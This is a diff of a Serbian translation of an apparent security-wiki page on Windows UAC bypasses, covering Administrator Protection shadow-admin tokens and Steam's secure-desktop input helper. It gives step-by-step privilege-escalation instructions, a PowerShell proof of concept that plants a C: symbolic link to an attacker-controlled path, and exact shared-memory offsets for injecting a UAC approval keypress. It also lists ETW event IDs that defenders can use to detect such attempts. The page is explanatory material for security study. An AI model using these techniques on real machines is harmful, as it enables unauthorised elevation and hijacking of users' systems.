+Функција „Administrator Protection“ у Windows-у 11 25H2 користи токене администратора у сенци са мапама `\Sessions\0\DosDevices/<LUID>` по сесији. Директоријум се креира по потреби помоћу `SeGetTokenDeviceMap` при првом разрешавању `\??`. Ако се нападач представи токеном администратора у сенци само на нивоу **SecurityIdentification**, директоријум се креира тако да је нападач **власник** (наслеђује `CREATOR OWNER`), што омогућава везе са словима дискова које имају предност над `\GLOBAL??`.<sup>[[7]](#references)</sup>
 
-**Koraci:**
+**Кораци:**
 
-1. Iz sesije sa niskim privilegijama pozovite `RAiProcessRunOnce` da biste pokrenuli `runonce.exe` shadow-admin bez prompta.
-2. Duplirajte njegov primarni token u token nivoa **identification** i impersonirajte ga dok otvarate `\??` kako biste forsirali kreiranje `\Sessions\0\DosDevices/<LUID>` u vlasništvu napadača.
-3. Kreirajte simbolički link `C:` u tom direktorijumu koji pokazuje na skladište pod kontrolom napadača; naredni pristupi sistemu datoteka u toj sesiji razrešavaju `C:` kao putanju napadača, što omogućava DLL/file hijack bez prompta.
+1. Из сесије са ниским привилегијама позовите `RAiProcessRunOnce` да бисте покренули `runonce.exe` администратора у сенци без упита.
+2. Дуплирајте његов примарни токен као токен за **идентификацију** и представите се као тај токен док отварате `\??`, како бисте изнудили креирање `\Sessions\0\DosDevices/<LUID>` у власништву нападача.
+3. Тамо направите симболичку везу `C:` која показује на складиште под контролом нападача; наредни приступи систему датотека у тој сесији разрешавају `C:` као путању нападача, што омогућава отмицу DLL датотека/датотека без упита.
 
-**PowerShell PoC (NtObjectManager):**
+**PowerShell demonstracija koncepta (NtObjectManager):**
 ```powershell
 $pid = Invoke-RAiProcessRunOnce
 $p = Get-Process -Id $pid
@@ -400,7 +400,7 @@ $auth = Get-NtTokenId -Authentication -Token $id
 New-NtSymbolicLink "\Sessions\0\DosDevices/$auth/C:" "\??\\C:\\Users\\attacker\\loot"
 ```
 
-Na preview hostovima, Administrator Protection beleži odobrenja i neuspehe kao ETW događaje **15031** i **15032** pod `Microsoft-Windows-LUA` providerom. Događaji sadrže SID podnosioca zahteva, putanju aplikacije, ishod, upravljani administratorski nalog i metod autentifikacije, tako da ponovljeni pokušaji eksploatacije ili neuspešno upravljanje UI-jem nisu bez telemetrije.<sup>[[10]](#references)</sup>
+Na probnim verzijama sistema, Administrator Protection beleži odobrenja i neuspehe kao ETW događaje **15031** i **15032** u okviru dobavljača `Microsoft-Windows-LUA`. Događaji sadrže SID podnosioca zahteva, putanju aplikacije, ishod, upravljani administratorski nalog i metod potvrde identiteta, tako da ponovljeni pokušaji iskorišćavanja ranjivosti ili neuspešno upravljanje interfejsom ne prolaze bez telemetrijskih tragova.<sup>[[10]](#references)</sup>
 
 ```cmd
 logman start AdminProtectionTrace -p {93c05d69-51a3-485e-877f-1806a8731346} -ets
@@ -410,27 +410,27 @@ logman stop AdminProtectionTrace -ets
 
 
 
-### Unos sa bezbedne radne površine prosleđen kroz upisivi ring bafer u deljenoj memoriji
+### <span class="translation-source-anchor" id="secure-desktop-input-forwarded-through-a-writable-shared-memory-ring"></span>Unos sa zaštićene radne površine prosleđen kroz prsten deljene memorije u koji se može upisivati
 
-Pomoćni proces za bezbednu radnu površinu može da ugrozi UAC prompt ako korisnik sa srednjim nivoom integriteta može da piše u njegov input IPC. U prijavljenom dizajnu Steam-a, `IClientSecureDesktop::BStartStreaming` pokreće `secure_desktop_capture.exe` kao SYSTEM na `winsta0\winlogon`. Izlaže `Global\SecureDesktopInput_mem-IPCWrapper` sa korisničkim pristupom `GENERIC_ALL`; pomoćni proces čita unose iz ring bafera i poziva `SendInput` na bezbednoj radnoj površini. Ovo se razlikuje od UIAccess-a ili menjanja vrednosti `PromptOnSecureDesktop`: unos prosleđuje proces koji već radi na toj radnoj površini. Pogledajte [pokretanje service IPC-a](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc) da biste videli kako klijent dolazi do ovog handler-a. <sup>[[15]](#references)[[16]](#references)</sup>
+Pomoćni program za zaštićenu radnu površinu može da ugrozi UAC upit ako korisnik sa srednjim nivoom integriteta može da upisuje u njegov IPC za unos. U opisanom dizajnu aplikacije Steam, `IClientSecureDesktop::BStartStreaming` pokreće `secure_desktop_capture.exe` kao SYSTEM na `winsta0\winlogon`. Izlaže `Global\SecureDesktopInput_mem-IPCWrapper` sa korisničkim pristupom `GENERIC_ALL`; pomoćni program preuzima unose iz prstena i poziva `SendInput` na zaštićenoj radnoj površini. Ovo se razlikuje od UIAccess-a ili menjanja postavke `PromptOnSecureDesktop`: unos prosleđuje proces koji se već izvršava na toj površini. Pogledajte [pokretanje IPC-a usluge](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#shared-memory-bootstrap-into-privileged-service-ipc) da biste videli kako klijent dolazi do ovog rukovaoca. <sup>[[15]](#references)[[16]](#references)</sup>
 
-Ring bafer ima 128 slotova od po 173 bajta. Brojači upisa i čitanja nalaze se na adresama `0x414` i `0x418`, a slot `N` na adresi `0x41c + 173*N`. Postavite prvi bajt slota na `0` za običan tekst, kopirajte 40-bajtni Windows `INPUT` odmah iza njega, a zatim uvećajte brojač upisa. Za administratora sa srednjim nivoom integriteta koji vidi prompt za saglasnost, pritisak i otpuštanje tastera `Y` može da aktivira potvrdno UAC dugme nakon pokretanja izvršne datoteke koja traži povišene privilegije; ne može da odgovori na prompt za akreditive standardnog korisnika. **Provera saglasnosti je i dalje bitna**: pomoćni proces prosleđuje unos tek pošto korisnik odobri njegov `InputEnabled` prompt za tekući period autorizacije od 90 dana. Samo mapiranje sa dozvolama za čitanje i pisanje nije dokaz da unos stiže do prompta; uporedite brojač čitanja pre i posle kontrolisanog testa. <sup>[[15]](#references)[[16]](#references)</sup>
+Prsten ima 128 slotova od po 173 bajta. Brojači upisa i čitanja nalaze se na adresama `0x414` i `0x418`, a slot `N` na adresi `0x41c + 173*N`. Postavite prvi bajt slota na `0` za nešifrovani tekst, odmah iza njega kopirajte Windows strukturu `INPUT` od 40 bajtova, a zatim uvećajte brojač upisa. Za administratora sa srednjim nivoom integriteta koji vidi upit za saglasnost, pritisak i otpuštanje tastera `Y` može da aktivira potvrdnu UAC kontrolu nakon pokretanja izvršne datoteke koja traži povišene privilegije; ne može da odgovori na upit za akreditive standardnog korisnika. **Provera saglasnosti i dalje je važna**: pomoćni program prosleđuje unos tek nakon što korisnik odobri njegov upit `InputEnabled` za tekući period autorizacije od 90 dana. Samo mapiranje koje je moguće čitati i u koje je moguće upisivati ne dokazuje da unos stiže do upita; uporedite brojač čitanja pre i posle kontrolisanog testa. <sup>[[15]](#references)[[16]](#references)</sup>
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
 - [1] [LOLBAS: Iscsicpl.exe](https://lolbas-project.github.io/lolbas/Binaries/Iscsicpl/)
-- [2] [Microsoft Docs – Kako funkcioniše User Account Control](https://learn.microsoft.com/windows/security/identity-protection/user-account-control/how-user-account-control-works)
+- [2] [Microsoft Docs – Kako funkcioniše kontrola korisničkog naloga](https://learn.microsoft.com/windows/security/identity-protection/user-account-control/how-user-account-control-works)
 - [3] [UACME – Zbirka tehnika za zaobilaženje UAC-a](https://github.com/hfiref0x/UACME)
 - [4] [WinPwnage – Skener kompatibilnosti i pokretač za zaobilaženje UAC-a](https://github.com/rootm0s/WinPwnage)
-- [5] [Checkpoint Research – KONNI koristi AI za generisanje PowerShell backdoor-a](https://research.checkpoint.com/2026/konni-targets-developers-with-ai-malware/)
-- [6] [Check Point Research – Operacija TrueChaos: iskorišćavanje 0-day ranjivosti protiv vladinih meta u jugoistočnoj Aziji](https://research.checkpoint.com/2026/operation-truechaos-0-day-exploitation-against-southeast-asian-government-targets/)
+- [5] [Checkpoint Research – KONNI koristi veštačku inteligenciju za generisanje PowerShell pozadinskih vrata](https://research.checkpoint.com/2026/konni-targets-developers-with-ai-malware/)
+- [6] [Check Point Research – Operacija TrueChaos: iskorišćavanje ranjivosti nultog dana protiv ciljeva u vladama jugoistočne Azije](https://research.checkpoint.com/2026/operation-truechaos-0-day-exploitation-against-southeast-asian-government-targets/)
 - [7] [Project Zero – Zaobilaženje Windows Administrator Protection-a](https://projectzero.google/2026/26/windows-administrator-protection.html)
 - [8] [Sigma / Detection.FYI – Zaobilaženje UAC-a pomoću zadatka SilentCleanup](https://detection.fyi/sigmahq/sigma/windows/registry/registry_set/registry_set_bypass_uac_using_silentcleanup_task/)
-- [9] [R41N3RZUF477 – Zaobilaženja pomoću UnifiedConsent, TabTip i Narrator uz opciju Always Notify](https://github.com/hfiref0x/UACME/issues/173)
+- [9] [R41N3RZUF477 – Zaobilaženje UnifiedConsent, TabTip i Narrator opcije „Uvek me obavesti“](https://github.com/hfiref0x/UACME/issues/173)
 - [10] [Microsoft Learn – Zaštita administratora](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/administrator-protection/)
-- [11] [Google Project Zero – Pozivanje lokalnih Windows RPC servera iz .NET-a](https://projectzero.google/2019/12/calling-local-windows-rpc-servers-from.html)
-- [12] [Kaspersky Securelist – HoneyMyte unapređuje CoolClient pomoću potpisanog Windows kernel rootkita](https://securelist.com/honeymyte-coolclient-driver-rootkit/121028)
-- [13] [Group-IB – KGB RAT: potpuno neotkriveni Windows trojanac napravljen za špijuniranje, krađu i zastrašivanje](https://www.group-ib.com/blog/kgb-rat-windows-fud-trojan/)
+- [11] [Google Project Zero – Позивање локалних Windows RPC сервера из .NET-а](https://projectzero.google/2019/12/calling-local-windows-rpc-servers-from.html)
+- [12] [Kaspersky Securelist – HoneyMyte унапређује CoolClient потписаним Windows kernel руткитом](https://securelist.com/honeymyte-coolclient-driver-rootkit/121028)
+- [13] [Group-IB – KGB RAT: потпуно неоткривљив Windows тројанац направљен за шпијунирање, крађу и терорисање](https://www.group-ib.com/blog/kgb-rat-windows-fud-trojan/)
 - [14] [LOLBAS – ComputerDefaults.exe](https://lolbas-project.github.io/lolbas/Binaries/ComputerDefaults/)
-- [15] [Atredis – Okretanje ventila](https://atredis.com/blog/2026/10/28/turning-the-valve)
-- [16] [Atredis – PoC-ovi za Okretanje ventila](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
+- [15] [Atredis – Окретање вентила](https://atredis.com/blog/2026/10/28/turning-the-valve)
+- [16] [Atredis – Докази концепта за окретање вентила](https://github.com/atredispartners/proof-of-concept/tree/main/turning-the-valve/code)
